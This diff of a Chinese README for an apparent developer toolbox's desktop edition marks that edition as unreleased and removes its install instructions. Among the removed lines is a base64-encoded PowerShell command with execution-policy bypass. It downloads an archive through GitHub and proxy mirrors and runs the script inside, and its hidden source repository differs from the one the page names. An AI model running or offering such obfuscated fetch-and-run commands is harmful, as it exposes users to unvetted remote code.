@@ -2,11 +2,20 @@
 
 **DSH 开发工具箱 · 桌面版** —— 和安卓那份同一个仓库，另一份发行物：包名 `dsh-unrestricted-desktop`，版本线 **1.0.x**。
 
-当前版本 **1.0.5**（2026-12-08）· 换掉了整条安装链路：不再走 pnpm，只用 Windows 自带的 PowerShell 与 tar · 校验值见 Release 里的 `SHA256SUMS`
+> ## ⚠ 当前状态：**未发布**
+>
+> 本仓库目前只有安卓线一个发行版（`v1.8.8-xi.2`）。**桌面版尚无任何 Release 资产**，
+> 本文档描述的安装链路（`desktop-latest` tag、`dsh-unrestricted-desktop.tgz`、
+> `SHA256SUMS`）在当前仓库里**全部不可下载**（HTTP 404）。
+>
+> 本地也没有桌面版的构建产物。下面保留的是**构建与发布规格**，不是可执行的下载指引。
+> 要真正发布桌面版，需要：① 打出 `dsh-unrestricted-desktop.tgz`（含 `install-dshgo.ps1`）
+> ② 建 `desktop-latest` Release 并上传资产 ③ 回填本页与 [VERSIONS.json](VERSIONS.json) 的实际
+> 体积与 SHA-256。在那之前，请只看安卓线：[README.md](README.md)。
 
 <p align="center">
-  <a href="https://github.com/Trace520/xi-tool/releases/tag/desktop-latest"><img alt="Windows 10/11 · macOS" src="https://img.shields.io/badge/Windows-10%2F11%20%C2%B7%20macOS-4B67B4?style=flat-square&logo=windows11&logoColor=white&labelColor=2B3245"></a>
-  <a href="https://github.com/Trace520/xi-tool/releases/tag/desktop-latest"><img alt="桌面版 1.0.5" src="https://img.shields.io/badge/%E6%A1%8C%E9%9D%A2%E7%89%88-1.0.5-4B67B4?style=flat-square&color=4B67B4&labelColor=2B3245"></a>
+  <img alt="Windows 10/11 · macOS（未发布）" src="https://img.shields.io/badge/Windows-10%2F11%20%C2%B7%20macOS-4B67B4?style=flat-square&logo=windows11&logoColor=white&labelColor=2B3245">
+  <img alt="桌面版 未发布" src="https://img.shields.io/badge/%E6%A1%8C%E9%9D%A2%E7%89%88-%E6%9C%AA%E5%8F%91%E5%B8%83-8A8F98?style=flat-square&color=8A8F98&labelColor=2B3245">
   <a href="LICENSE"><img alt="许可证 AGPL-3.0" src="https://img.shields.io/badge/%E8%AE%B8%E5%8F%AF%E8%AF%81-AGPL--3.0-4B67B4?style=flat-square&labelColor=2B3245"></a>
 </p>
 
@@ -14,22 +23,24 @@
 
 ---
 
-## 恒链 · 永远最新
+## 发布规格（未发布 · 供构建时对照）
+
+下面这些地址**在当前仓库里都还不存在**，是发布时要满足的契约；不要把它们当现成下载链接。
 
 ```
-https://github.com/Trace520/xi-tool/releases/download/desktop-latest/dsh-unrestricted-desktop.tgz
+https://github.com/Trace520/xi-tool/releases/download/desktop-latest/dsh-unrestricted-desktop.tgz   # 404：未发布
 ```
 
-| 项 | 值 |
+| 项 | 发布时应满足 |
 |---|---|
 | Release tag | `desktop-latest` —— tag 不动、资产名不动，只换内容 |
-| 资产 | `dsh-unrestricted-desktop.tgz`（1,289,919 字节） |
-| SHA-256 | 见同 Release 的 [`SHA256SUMS`](https://github.com/Trace520/xi-tool/releases/download/desktop-latest/SHA256SUMS)（每次发版都会变，别背数字） |
-| 锁死版本 | `releases/download/desktop-v1.0.5/dsh-unrestricted-desktop-1.0.5.tgz` |
-| 机器可读清单 | [VERSIONS.json](VERSIONS.json) |
+| 资产 | `dsh-unrestricted-desktop.tgz`（含 `install-dshgo.ps1`；体积以实际构建为准） |
+| SHA-256 | 发布时把实际值写进同 Release 的 `SHA256SUMS`，并同步回填本页与 `VERSIONS.json` |
+| 锁死版本 | `releases/download/desktop-v<版本>/dsh-unrestricted-desktop-<版本>.tgz` |
+| 机器可读清单 | [VERSIONS.json](VERSIONS.json)（桌面段当前标记 `status: unreleased`） |
 | 完整文档 | 本页；安卓看 [README.md](README.md) |
 
-> `releases/latest` **不指向桌面版** —— 它永远给安卓那条版本线（1.7.x）。桌面版只认 `desktop-latest`。
+> `releases/latest` **不指向桌面版** —— 它永远给安卓那条版本线（1.7.x）。桌面版发布后只认 `desktop-latest`。
 
 ---
 
@@ -49,21 +60,22 @@ https://github.com/Trace520/xi-tool/releases/download/desktop-latest/dsh-unrestr
 
 托盘图标右键 → 退出。只关窗口不算：宿主只在启动时读 profile 与 bundle，进程还在，下次启动就会用旧清单。
 
-### 2 · 一条命令（推荐）
+### 2 · 一条命令（未发布 · 暂不可用）
 
-PowerShell 或 cmd 都行，粘这一整条：
+桌面版本地没有构建产物，仓库里也没有 `desktop-latest` Release，**这条命令还没有可下载的目标**。
+下面是发布后要挂出的命令规格，现在贴了只会 404，别用。
 
-```
-powershell -NoProfile -ExecutionPolicy Bypass -EncodedCommand JABnAGgAPQAnAGgAdAB0AHAAcwA6AC8ALwBnAGkAdABoAHUAYgAuAGMAbwBtAC8AbABpAG4AZwBzAG0AYQBsAGwAYwBvAGQAZQAvAGQAcwBoAGcAbwAtAHAAdQByAGcAZQAvAHIAZQBsAGUAYQBzAGUAcwAvAGQAbwB3AG4AbABvAGEAZAAvAGQAZQBzAGsAdABvAHAALQBsAGEAdABlAHMAdAAvAGQAcwBoAC0AdQBuAHIAZQBzAHQAcgBpAGMAdABlAGQALQBkAGUAcwBrAHQAbwBwAC4AdABnAHoAJwAKACQAcwByAGMAPQBAACgAJABnAGgALAAiAGgAdAB0AHAAcwA6AC8ALwBnAGgAcAByAG8AeAB5AC4AbgBlAHQALwAkAGcAaAAiACwAIgBoAHQAdABwAHMAOgAvAC8AZwBoAC0AcAByAG8AeAB5AC4AYwBvAG0ALwAkAGcAaAAiACkACgAkAGQAPQAiACQAZQBuAHYAOgBUAEUATQBQAFwAZABzAGgAZwBvAC0AaQBuAHMAdABhAGwAbAAiAAoAJABvAGsAPQAkAGYAYQBsAHMAZQAKAGYAbwByAGUAYQBjAGgAKAAkAHUAIABpAG4AIAAkAHMAcgBjACkAewAKACAAIAAkAHQAPQAiACQAZQBuAHYAOgBUAEUATQBQAFwAZABzAGgALQB1AG4AcgBlAHMAdAByAGkAYwB0AGUAZAAtAGQAZQBzAGsAdABvAHAALgB0AGcAegAiAAoAIAAgAFIAZQBtAG8AdgBlAC0ASQB0AGUAbQAgACQAdAAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAKACAAIABXAHIAaQB0AGUALQBIAG8AcwB0ACAAIgALTn2PGv8kAHUAIgAgAC0ARgBvAHIAZQBnAHIAbwB1AG4AZABDAG8AbABvAHIAIABDAHkAYQBuAAoAIAAgAGkAZgAoAEcAZQB0AC0AQwBvAG0AbQBhAG4AZAAgAGMAdQByAGwALgBlAHgAZQAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQApAHsACgAgACAAIAAgACYAIABjAHUAcgBsAC4AZQB4AGUAIAAtAEwAIAAtAC0AZgBhAGkAbAAgAC0ALQByAGUAdAByAHkAIAAyACAALQAtAGMAbwBuAG4AZQBjAHQALQB0AGkAbQBlAG8AdQB0ACAAMgAwACAALQAtAG0AYQB4AC0AdABpAG0AZQAgADMAMAAwACAALQBvACAAJAB0ACAAJAB1ACAAMgA+ACQAbgB1AGwAbAAKACAAIAB9AGUAbABzAGUAewAKACAAIAAgACAAdAByAHkAewAgAEkAbgB2AG8AawBlAC0AVwBlAGIAUgBlAHEAdQBlAHMAdAAgAC0AVQBzAGUAQgBhAHMAaQBjAFAAYQByAHMAaQBuAGcAIAAtAFUAcgBpACAAJAB1ACAALQBPAHUAdABGAGkAbABlACAAJAB0ACAALQBUAGkAbQBlAG8AdQB0AFMAZQBjACAAMwAwADAAIAB9AGMAYQB0AGMAaAB7AH0ACgAgACAAfQAKACAAIABpAGYAKAAtAG4AbwB0ACAAKABUAGUAcwB0AC0AUABhAHQAaAAgACQAdAApACkAewAgAFcAcgBpAHQAZQAtAEgAbwBzAHQAIAAiACAAIADejw1OCk4M/2JjC04ATmFnv37vjSIAIAAtAEYAbwByAGUAZwByAG8AdQBuAGQAQwBvAGwAbwByACAAWQBlAGwAbABvAHcAOwAgAGMAbwBuAHQAaQBuAHUAZQAgAH0ACgAgACAAaQBmACgAKABHAGUAdAAtAEkAdABlAG0AIAAkAHQAKQAuAEwAZQBuAGcAdABoACAALQBsAHQAIAAyADAAMAAwADAAMAApAHsAIABXAHIAaQB0AGUALQBIAG8AcwB0ACAAIgAgACAAh2X2Tg1OjFt0ZQz/YmMLTgBOYWe/fu+NIgAgAC0ARgBvAHIAZQBnAHIAbwB1AG4AZABDAG8AbABvAHIAIABZAGUAbABsAG8AdwA7ACAAYwBvAG4AdABpAG4AdQBlACAAfQAKACAAIABSAGUAbQBvAHYAZQAtAEkAdABlAG0AIAAkAGQAIAAtAFIAZQBjAHUAcgBzAGUAIAAtAEYAbwByAGMAZQAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAKACAAIABOAGUAdwAtAEkAdABlAG0AIAAtAEkAdABlAG0AVAB5AHAAZQAgAEQAaQByAGUAYwB0AG8AcgB5ACAALQBGAG8AcgBjAGUAIAAkAGQAfABPAHUAdAAtAE4AdQBsAGwACgAgACAAJgAgAHQAYQByAC4AZQB4AGUAIAAtAHgAZgAgACQAdAAgAC0AQwAgACQAZAAKACAAIABpAGYAKAAtAG4AbwB0ACAAKABUAGUAcwB0AC0AUABhAHQAaAAgACIAJABkAFwAcABhAGMAawBhAGcAZQBcAGkAbgBzAHQAYQBsAGwALQBkAHMAaABnAG8ALgBwAHMAMQAiACkAKQB7ACAAVwByAGkAdABlAC0ASABvAHMAdAAgACIAIAAgAIVRuVsNTvlbDP9iYwtOAE5hZ79+740iACAALQBGAG8AcgBlAGcAcgBvAHUAbgBkAEMAbwBsAG8AcgAgAFkAZQBsAGwAbwB3ADsAIABjAG8AbgB0AGkAbgB1AGUAIAB9AAoAIAAgAFcAcgBpAHQAZQAtAEgAbwBzAHQAIAAoACIAIAAgAPJdC059jyAAewAwADoATgAwAH0AIABXW4KCIgAgAC0AZgAgACgARwBlAHQALQBJAHQAZQBtACAAJAB0ACkALgBMAGUAbgBnAHQAaAApACAALQBGAG8AcgBlAGcAcgBvAHUAbgBkAEMAbwBsAG8AcgAgAEcAcgBlAGUAbgAKACAAIAAmACAAcABvAHcAZQByAHMAaABlAGwAbAAgAC0ATgBvAFAAcgBvAGYAaQBsAGUAIAAtAEUAeABlAGMAdQB0AGkAbwBuAFAAbwBsAGkAYwB5ACAAQgB5AHAAYQBzAHMAIAAtAEYAaQBsAGUAIAAiACQAZABcAHAAYQBjAGsAYQBnAGUAXABpAG4AcwB0AGEAbABsAC0AZABzAGgAZwBvAC4AcABzADEAIgAgAC0AVABnAHoAIAAkAHQAIAAtAEYAbwByAGMAZQAKACAAIAAkAG8AawA9ACQAdAByAHUAZQAKACAAIABiAHIAZQBhAGsACgB9AAoAaQBmACgALQBuAG8AdAAgACQAbwBrACkAewAgAFcAcgBpAHQAZQAtAEgAbwBzAHQAIAAnAAlOYWe/fu+N/ZChbN6PCk4a/wJjKk6vaFBbDP8WYktiqFILTiAAdABnAHoAIAAOVCh1LGcwV6OQYWd9VOROJwAgAC0ARgBvAHIAZQBnAHIAbwB1AG4AZABDAG8AbABvAHIAIABSAGUAZAA7ACAAZQB4AGkAdAAgADEAIAB9AA==
-```
+发布时应满足的契约：
 
-它依次试三条下载线路（GitHub 直链 → `ghproxy.net` → `gh-proxy.com`），每个都先验「体积够大 + 包内有 `install-dshgo.ps1`」，通过才调安装器。看到 `回读校验通过` 与 `装好了` 就是成功。**不需要管理员权限**，写的是当前用户的 `%USERPROFILE%\.dsh`。
-
-为什么是编码形式：同一段脚本用 `powershell -Command "…"` 传，会被外层双引号先做变量展开（`$env:` / `$t` 提前被换掉），粘进 PowerShell 必报语法错；`-EncodedCommand` 是 UTF-16LE base64，三种终端怎么粘都不会坏。
+- 直链：`https://github.com/Trace520/xi-tool/releases/download/desktop-latest/dsh-unrestricted-desktop.tgz`
+- 三条线路依次试：GitHub 直链 → `ghproxy.net` 前缀 → `gh-proxy.com` 前缀
+- 每路先验「体积够大 + 包内 `install-dshgo.ps1` 存在」，通过才调安装器
+- 装到当前用户 `%USERPROFILE%\.dsh`，不需要管理员权限
 
 线路抽风时也可以直接拼镜像前缀下载：
 
 ```
+# 未发布：以下地址当前返回 404，仅在此记录发布后的镜像格式
 https://ghproxy.net/https://github.com/Trace520/xi-tool/releases/download/desktop-latest/dsh-unrestricted-desktop.tgz
 https://gh-proxy.com/https://github.com/Trace520/xi-tool/releases/download/desktop-latest/dsh-unrestricted-desktop.tgz
 ```
